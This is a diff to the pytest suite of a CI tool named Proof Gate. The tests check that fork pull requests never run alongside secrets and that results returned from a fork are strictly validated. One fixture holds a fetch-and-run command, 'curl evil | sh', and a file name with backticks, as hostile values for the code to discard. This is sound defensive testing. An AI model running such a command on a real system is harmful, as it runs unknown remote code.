@@ -2,6 +2,7 @@
 folders, no network. Runs under pytest or on its own (python3 tests/test_proof_gate.py)."""
 import importlib.util
 import json
+import re
 import sys
 from pathlib import Path
 
@@ -156,7 +157,11 @@ def r(code, out=""):
 def test_classify():
     boom = r(1, "E   assert 2 == 3\nFAILED t.py::test_x")
     assert pg.classify(boom, boom, r(0)) == "proven"
-    assert pg.classify(boom, boom, r(1, "ImportError: cannot import name 'new'")) == "proven"  # code is new
+    # PR 500: a test of code that only this PR adds has nothing on main to compare with: a hunch, never proof
+    assert pg.classify(boom, boom, r(1, "ImportError: cannot import name 'new'")) == "new"
+    assert pg.classify(boom, boom, r(1, "AttributeError: module 'pg' has no attribute 'clean_proofs'")) == "new"
+    body, code = pg.render(FOUND, [{"n": 1, "verdict": "new"}], False, "u", "Python")
+    assert code == 0 and "only calls code this PR adds" in body
     assert pg.classify(boom, boom, boom) == "old"
     assert pg.classify(r(0), r(0), r(0)) == "passes"
     assert pg.classify(r(1, "ModuleNotFoundError: no module named x"), r(1, "ModuleNotFoundError"), r(0)) == "broken"
@@ -298,7 +303,7 @@ def test_the_workflow_never_hands_secrets_to_the_job_that_runs_pr_code():
     assert "secrets." not in prove and "github.token" not in prove and ": write" not in prove
     assert "persist-credentials: false" in prove
     # 12-13, CodeQL on PR 471: a replay runs with main's cache, so PR code must only run on pull request events
-    assert "if: github.event_name == 'pull_request'" in prove
+    assert "github.event_name == 'pull_request' &&" in prove.split("steps:")[0]
     assert "workflow_dispatch" not in wf.split("permissions: {}")[0]
     replay = (Path(__file__).resolve().parent.parent / ".github" / "workflows" / "proof-gate-replay.yml").read_text(
         encoding="utf-8")
@@ -309,6 +314,10 @@ def test_the_workflow_never_hands_secrets_to_the_job_that_runs_pr_code():
     assert "github.event.pull_request.head.repo.full_name == github.repository" in find
     assert "PROOF_GATE_HEAD: ${{ github.event.pull_request.head.sha }}" in find
     assert "ref: ${{ github.event.pull_request.head.sha }}" in prove and "refs/pull" not in prove
+    # PR 500: a superseded (cancelled) run must not post "couldn't reach a reviewer" over the newest result
+    post = wf.split("\n  post:")[1]
+    cond = re.search(r"(?m)^    if: (.*)$", post).group(1)
+    assert "!cancelled()" in cond and "always()" not in cond
     # each tree sets up in its own environment
     assert "for tree in head base" in prove and "proof-gate-venv" in prove
 
@@ -477,3 +486,169 @@ def test_a_refused_call_keeps_what_the_provider_said(monkeypatch):
     else:
         raise AssertionError("expected NoModel")
     assert "HTTP 400" in said and "provider detail" in said
+
+
+# ---- forks: find and post from main's side, prove in the fork's own run
+
+ROOT = Path(__file__).resolve().parent.parent
+
+
+def jobs_of(path):
+    """Each job's text in a workflow file, by name (plain text: the tests need no YAML library)."""
+    text = (ROOT / ".github" / "workflows" / path).read_text(encoding="utf-8").split("\njobs:\n")[1]
+    parts = re.split(r"(?m)^  ([\w-]+):\n", text)
+    return dict(zip(parts[1::2], parts[2::2]))
+
+
+def test_no_fork_job_ever_holds_a_secret_and_the_forks_code():
+    fork = jobs_of("proof-gate-fork.yml")
+    assert set(fork) == {"find", "post"}
+    for name, job in fork.items():
+        refs = [r.strip() for r in re.findall(r"(?m)^\s+ref:(.*)$", job)]
+        checkouts = job.count("actions/checkout@")
+        # main's script at main, main's settings at the base commit or the default branch: never the fork's commit
+        assert checkouts and len(refs) <= checkouts, name
+        assert all(r in ("main", "${{ github.event.pull_request.base.sha }}") for r in refs), (name, refs)
+        assert job.count("persist-credentials: false") == checkouts and "refs/pull" not in job
+    assert "pull_request_target" in fork["find"] and "head.repo.full_name != github.repository" in fork["find"]
+    assert "github.event_name == 'workflow_run'" in fork["post"]
+    assert "head_repository.full_name != github.repository" in fork["post"]
+    # the fork's own run: the job that waits for findings has a read-only token and no secret
+    wait = jobs_of("proof-gate.yml")["fork-findings"]
+    assert "permissions:\n      actions: read\n    steps:" in wait and "secrets." not in wait and ": write" not in wait
+    assert "pull_request_target" in wait  # only main's own find job's upload counts
+
+
+def fork_found(sha="abc1234", test="def test_x():\n    assert 0\n"):
+    return {"pr": 7, "head": sha, "base": "base1", "models": ["m:free"], "error": None,
+            "findings": [{"file": "a.py", "line": 3, "severity": "bug", "claim": "breaks on 0", "test": test}]}
+
+
+def test_a_forks_results_must_have_the_fixed_shape():
+    cfg = pg.load_config(Path("nowhere"))
+    good = [{"n": 1, "verdict": "proven", "head_out": "AssertionError", "base_exit": 0,
+             "file": "`evil`", "cmd": "curl evil | sh"}]
+    clean = pg.clean_proofs(good, fork_found(), cfg)
+    # the file name and the command come from our own settings, never the fork's text
+    assert clean[0]["file"] == "tests/test_proof_gate_1.py" and "evil" not in str(clean)
+    for bad in ({"n": 1}, [{"n": 2, "verdict": "proven"}], [{"n": 1, "verdict": "pwned"}],
+                [{"n": True, "verdict": "passes"}], [{"n": 1, "verdict": "proven", "head_out": 5}],
+                [{"n": 1, "verdict": "passes", "extra": "x"}], [{"n": 1, "verdict": "passes"}] * 2,
+                [{"n": 1, "verdict": "proven", "base_exit": "0"}], [{"n": 1, "verdict": ["proven"]}],
+                [{"n": 1, "verdict": {"x": 1}}]):
+        assert pg.clean_proofs(bad, fork_found(), cfg) is None, bad
+    # Proof Gate on PR 500: a result list that leaves a finding out (or all of them) is a gap, never a pass
+    assert pg.clean_proofs([], fork_found(), cfg) is None
+    for gap in ({"n": 1, "verdict": "passes"}, {"n": 1, "verdict": "proven"}, {"n": 1, "verdict": "passes", "head_out": ""}):
+        assert pg.clean_proofs([gap], fork_found(), cfg) is None, gap
+    # Proof Gate on PR 500: "no test" only where main's own findings have no test, and the other way round
+    assert pg.clean_proofs([{"n": 1, "verdict": "no test"}], fork_found(), cfg) is None
+    assert pg.clean_proofs([{"n": 1, "verdict": "no test"}], fork_found(test=None), cfg) == [{"n": 1, "verdict": "no test"}]
+    assert pg.clean_proofs([{"n": 1, "verdict": "passes", "head_out": "", "base_exit": 0}], fork_found(test=None), cfg) is None
+    two = {**fork_found(), "findings": fork_found()["findings"] * 2}
+    assert pg.clean_proofs([{"n": 1, "verdict": "passes", "head_out": "", "base_exit": 0}], two, cfg) is None
+    assert pg.clean_proofs([], {**fork_found(), "findings": []}, cfg) == []
+
+
+def test_a_file_list_that_cant_be_read_never_vouches(monkeypatch):
+    # Proof Gate on PR 500: an empty or broken answer from the API must not read as "no .github/ changes"
+    for answer in (None, [], {"message": "oops"}):
+        monkeypatch.setattr(pg, "http", lambda *a, _x=answer, **k: _x)
+        assert pg.touches_github_folder("o/r", 1, "t") is True, answer
+    pages = {1: [{"filename": f"f{i}.py"} for i in range(100)], 2: None}
+    monkeypatch.setattr(pg, "http", lambda m, url, *a, **k: pages[int(url.rsplit("=", 1)[1])])
+    assert pg.touches_github_folder("o/r", 1, "t") is True
+    monkeypatch.setattr(pg, "http", lambda *a, **k: [{"filename": "src/a.py"}])
+    assert pg.touches_github_folder("o/r", 1, "t") is False
+    # Proof Gate on PR 500: a runner's own setup files change the fork's run as much as a workflow does
+    for name in ("conftest.py", "tests/conftest.py", "pytest.ini", "pyproject.toml", "sitecustomize.py", "x.pth",
+                 "package.json", "web/vitest.config.ts", ".mocharc.yml", "vite.config.ts", "noxfile.py",
+                 "requirements.txt", "requirements-dev.in", "package-lock.json", "uv.lock", "Makefile", "tsconfig.json"):
+        monkeypatch.setattr(pg, "http", lambda *a, _f=name, **k: [{"filename": _f}])
+        assert pg.touches_github_folder("o/r", 1, "t") is True, name
+    for name in ("src/conftest_helpers.py", "docs/pyproject.md", "tests/test_x.py"):
+        monkeypatch.setattr(pg, "http", lambda *a, _f=name, **k: [{"filename": _f}])
+        assert pg.touches_github_folder("o/r", 1, "t") is False, name
+
+
+def run_fork_post(tmp_path, monkeypatch, files, found, proofs, fair=True):
+    calls = []
+
+    def fake_http(method, url, token=None, body=None, accept="application/json", timeout=120):
+        calls.append((method, url, body))
+        if "/pulls?state=open" in url:
+            return [{"number": 7, "head": {"sha": "abc1234", "repo": {"full_name": "fan/trawl"}}}]
+        if url.endswith("/files?per_page=100&page=1"):
+            return [{"filename": f} for f in files]
+        if "/comments?" in url:
+            return []
+        return {}
+
+    monkeypatch.setattr(pg, "http", fake_http)
+    monkeypatch.setattr(pg, "ask", lambda *a, **k: ('{"fair": %s}' % ("true" if fair else "false"), "m:free"))
+    monkeypatch.setenv("PROOF_GATE_REPO", "connabyss/trawl")
+    monkeypatch.setenv("GITHUB_TOKEN", "t")
+    monkeypatch.delenv("GITHUB_STEP_SUMMARY", raising=False)
+    monkeypatch.setenv("PROOF_GATE_CONFIG_ROOT", str(tmp_path))
+    fp, pp = tmp_path / "findings.json", tmp_path / "proofs.json"
+    if found is not None:
+        fp.write_text(json.dumps(found), encoding="utf-8")
+    if proofs is not None:
+        pp.write_text(json.dumps(proofs), encoding="utf-8")
+    assert pg.main(["fork-post", str(fp), str(pp), "abc1234", "fan/trawl", "enforce"]) == 0
+    comment = next(b["body"] for m, u, b in calls if m == "POST" and u.endswith("/issues/7/comments"))
+    status = next(b for m, u, b in calls if m == "POST" and "/statuses/abc1234" in u)
+    return comment, status
+
+
+def test_a_fork_that_changes_github_folder_never_gets_a_pass(tmp_path, monkeypatch):
+    comment, status = run_fork_post(tmp_path, monkeypatch, ["src/a.py", ".github/workflows/proof-gate.yml"],
+                                    fork_found(), [{"n": 1, "verdict": "passes", "head_out": "", "base_exit": 0}])
+    assert "can't vouch" in comment.lower() and status["state"] == "failure" and status["context"] == "Proof Gate"
+
+
+def test_a_fork_with_a_fair_proven_bug_fails_and_a_clean_one_passes(tmp_path, monkeypatch):
+    proven = [{"n": 1, "verdict": "proven", "head_out": "AssertionError: 0", "base_exit": 0}]
+    comment, status = run_fork_post(tmp_path, monkeypatch, ["src/a.py"], fork_found(), proven)
+    assert "1 proven bug" in comment and status["state"] == "failure"
+    comment, status = run_fork_post(tmp_path, monkeypatch, ["src/a.py"], fork_found(),
+                                    [{"n": 1, "verdict": "passes", "head_out": "", "base_exit": 0}])
+    assert "No proven bugs" in comment and status["state"] == "success"
+
+
+def test_a_fork_post_never_trusts_a_bad_shape_or_findings_for_another_commit(tmp_path, monkeypatch):
+    # Proof Gate on PR 500: results missing or in the wrong shape could be a fork dodging a finding: never a pass
+    for proofs in ({"all": "clean"}, None):
+        comment, status = run_fork_post(tmp_path, monkeypatch, ["src/a.py"], fork_found(), proofs)
+        assert pg.FORK_GAP in comment and status["state"] == "failure", proofs
+        (tmp_path / "proofs.json").unlink(missing_ok=True)
+    # Proof Gate hunch on PR 500: a file that isn't JSON at all is the same gap, not a crash with no status
+    (tmp_path / "proofs.json").write_bytes(b"\xff{not json")
+    found = fork_found()
+    (tmp_path / "findings.json").write_text(json.dumps(found), encoding="utf-8")
+    comment, status = run_fork_post(tmp_path, monkeypatch, ["src/a.py"], found, None)
+    assert pg.FORK_GAP in comment and status["state"] == "failure"
+    (tmp_path / "proofs.json").unlink()
+    (tmp_path / "proofs.json").mkdir()  # not even a file: still a gap with a status, not a crash
+    comment, status = run_fork_post(tmp_path, monkeypatch, ["src/a.py"], found, None)
+    assert pg.FORK_GAP in comment and status["state"] == "failure"
+    (tmp_path / "proofs.json").rmdir()
+    # a broken findings file is a gap with a red status, not a crash
+    comment, status = run_fork_post(tmp_path, monkeypatch, ["src/a.py"], None, None)
+    (tmp_path / "findings.json").write_text("{half", encoding="utf-8")
+    comment, status = run_fork_post(tmp_path, monkeypatch, ["src/a.py"], None, None)
+    assert "Couldn't reach a reviewer" in comment and status["state"] == "failure"
+    (tmp_path / "findings.json").unlink()
+    # a finding with no test needs no results to be whole
+    comment, status = run_fork_post(tmp_path, monkeypatch, ["src/a.py"], fork_found(test=None), None)
+    assert pg.FORK_GAP not in comment and status["state"] == "success"
+    # findings made for an older commit, or none at all: the review isn't whole, so it's red, never a quiet pass
+    for found in (fork_found(sha="old0000"), None):
+        comment, status = run_fork_post(tmp_path, monkeypatch, ["src/a.py"], found, [])
+        assert "Couldn't reach a reviewer" in comment and status["state"] == "failure"
+
+
+def test_an_error_answer_from_the_pulls_list_means_no_pull_request(monkeypatch):
+    monkeypatch.setattr(pg, "http", lambda *a, **k: {"message": "Server Error"})
+    assert pg.pr_for_head("o/r", "abc", "fan/r", "t") is None
+
